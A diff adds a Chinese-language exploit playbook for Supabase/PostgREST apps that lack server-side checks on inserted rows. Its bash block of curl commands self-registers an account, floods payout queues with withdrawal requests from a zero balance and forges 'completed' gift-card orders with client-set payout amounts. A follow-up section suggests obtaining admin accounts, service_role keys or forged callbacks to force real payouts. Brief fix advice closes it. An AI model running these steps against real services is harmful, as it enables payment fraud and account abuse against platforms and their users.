@@ -1,0 +1,80 @@
+# Supabase PostgREST 业务表无余额/资格校验：伪造提现单与"已完成"卖卡单
+
+## 适用/原理
+前端 SPA 用 Supabase SDK 直连后端，业务表（wallets / withdrawal_requests / card_orders / transactions 等）对 `authenticated` 角色开放 INSERT。
+常见误配：RLS 只按 `user_id = auth.uid` 隔离"读/改自己的行"，但 **INSERT 时不校验业务约束**（余额、资格、汇率、状态），也没有列级 GRANT / trigger / CHECK 去锁敏感列 → 客户端可任意提交 amount / rate / estimated_payout / actual_payout / status / verified_at。
+结果：任何注册用户（配合开放注册自助建号）都能往出款审核队列灌单，并伪造"已完成"订单。
+
+## 前置条件
+1. 已拿到 Supabase project URL + publishable/anon key（前端 chunk 硬编码）。
+2. GoTrue 开放注册且 mailer_autoconfirm=true（`GET /auth/v1/settings` 看 `disable_signup=false`、`mailer_autoconfirm=true`），自助 signup 能拿到 `access_token`（authenticated 会话）。
+3. `/rest/v1/` 能列出表（或从 chunk/源码猜出表名）。
+
+## 步骤（替换 PROJ / KEY / TOK / UID）
+
+```bash
+PROJ="https://<proj>.target92.example.com"; KEY="sb_publishable_xxx"
+# 0) 自助注册取会话
+EMAIL="test$(date +%s)@target91.example.com"
+TOK=$(curl -s -X POST "$PROJ/auth/v1/signup" -H "apikey: $KEY" -H 'Content-Type: application/json' \
+ -d "{\"email\":\"$EMAIL\",\"password\":\"Strong!Pass1\"}" | jq -r .access_token)
+UID=$(curl -s "$PROJ/auth/v1/user" -H "apikey: $KEY" -H "Authorization: Bearer $TOK" | jq -r .id)
+
+# 1) 记录初始余额（后续对比用）
+curl -s "$PROJ/rest/v1/wallets?select=*" -H "apikey: $KEY" -H "Authorization: Bearer $TOK"
+
+# 2) 余额 0 直接建提现单（关键判据：服务端不校验余额）
+curl -s -X POST "$PROJ/rest/v1/withdrawal_requests" \
+ -H "apikey: $KEY" -H "Authorization: Bearer $TOK" \
+ -H 'Content-Type: application/json' -H 'Prefer: return=representation' \
+ -d "{\"user_id\":\"$UID\",\"amount\":10,\"method\":\"paypal\",\"account_info\":\"test@example.com\"}"
+# 201 + status=pending → 可向出款队列灌单
+
+# 3) 客户端控制 status/rate/estimated_payout/actual_payout/verified_at 造"已完成"卖卡单
+curl -s -X POST "$PROJ/rest/v1/card_orders" \
+ -H "apikey: $KEY" -H "Authorization: Bearer $TOK" \
+ -H 'Content-Type: application/json' -H 'Prefer: return=representation' \
+ -d "{\"user_id\":\"$UID\",\"card_type\":\"Amazon\",\"card_name\":\"Amazon GC\",\"face_value\":100000,\"card_code\":\"zz\",\"rate\":1,\"estimated_payout\":100000,\"actual_payout\":100000,\"status\":\"completed\",\"verified_at\":\"2026-11-08T12:00:00Z\"}"
+# 201 回显 status=completed, rate=1.0, actual_payout=100000.00 → 敏感字段未锁
+
+# 4) 核对是否真入账（关键：不是 201 就算到账）
+curl -s "$PROJ/rest/v1/wallets?select=*" -H "apikey: $KEY" -H "Authorization: Bearer $TOK"
+curl -s "$PROJ/rest/v1/transactions?select=*" -H "apikey: $KEY" -H "Authorization: Bearer $TOK"
+
+# 5) 试探能否自己推进提现状态（多数被 RLS 静默拦截）
+curl -s -X PATCH "$PROJ/rest/v1/withdrawal_requests?id=eq.<单号>" \
+ -H "apikey: $KEY" -H "Authorization: Bearer $TOK" \
+ -H 'Content-Type: application/json' -H 'Prefer: return=representation' \
+ -d '{"status":"approved"}'
+# 200 [] = 0 行 → RLS 拦住
+
+# 6) 试探直接插 approved/paid 提现单（绕过审核态）
+curl -s -X POST "$PROJ/rest/v1/withdrawal_requests" \
+ -H "apikey: $KEY" -H "Authorization: Bearer $TOK" \
+ -H 'Content-Type: application/json' -H 'Prefer: return=representation' \
+ -d "{\"user_id\":\"$UID\",\"amount\":99999,\"method\":\"usdt\",\"account_info\":\"addr\",\"status\":\"approved\"}"
+# 实测 23514 CHECK 约束拒绝
+```
+
+## 判据（成立条件）
+- POST withdrawal_requests 在 `wallets.available_balance=0` 时仍返回 201 + `status=pending` ⇒ 服务端不校验余额/资格（成立）。
+- POST card_orders 提交 `status`/`rate`/`estimated_payout`/`actual_payout`/`verified_at` 后原样回显（未被覆盖/忽略）⇒ 敏感字段客户端可控（成立）。
+- **资金到账的唯一判据**：PATCH/审批后 `wallets.available_balance` 变大且 `transactions` 出现对应流水、通道侧实际打款。仅 POST 201/200 不算。
+
+## 证伪 / 常见失败原因（本轮全中后四条）
+- INSERT 被 `42501 insufficient privilege` / RLS 拒 → 表未对 authenticated 开放写（他人 user_id / 匿名 INSERT 实测均 42501）。转找 service_role key 泄漏、BFF 接口或管理员凭据。
+- INSERT 成功但服务端用 trigger/CHECK 强制初始态、忽略 body 里的 rate/payout → 只能建单不能伪造金额/状态，降级。实测：卡单 status 可伪造 completed，但提现单 status 有 `CHECK` 白名单（直接插 approved → 23514）。
+- PATCH 自己的单子返回 `200 []`（0 行）⇒ 审批/打款状态机不在普通用户权限内 ⇒ **资金未实际到账，不要写成成功**（实测）。完成的卖卡单不触发钱包入账：available_balance 恒 0、transactions 空。
+- 服务端无 RPC/Edge Function 可调（`/rest/v1/rpc/credit_wallet`、`approve_withdrawal` → 404）⇒ 没有自助补账/自助打款路径。
+- 别把"接口回显 success/201"当到账：以 wallets 入账 / transactions 记录 / 通道侧实际打款为准。
+
+## 结论（如实）
+自助注册 → 写单链条实际打通并可复现（201 落库）；伪造"已完成"卖卡单进审核队列、零余额灌 pending 提现单成立。但"真实下发到账"**不成立**，卡点在管理员侧"审核→打款"状态机（普通用户列级被锁、状态 CHECK 约束、无 RPC）。
+
+## 后续（若要真打到发货）
+需获得其一：管理员账号 / service_role key / 通道签名密钥 / 回调伪造。拿到后看 withdrawal_requests 审核→paid 的流转与 transactions 落账。Supabase project URL 后可试 `GET /rest/v1/` 枚举全部表与 `pg_*` 视图（需权限）。
+
+## 修复建议
+1. INSERT 策略/触发器强制 status 只能为初始态，列级 GRANT 仅暴露用户应填字段；敏感列（rate/payout/status/verified_*）禁客户端提交。
+2. 关闭 mailer_autoconfirm，注册需邮箱验证；评估 disable_signup。
+3. 金额计算与状态流转放服务端 RPC/Edge Function（auth.uid 校验 + 余额扣减 + 幂等）。
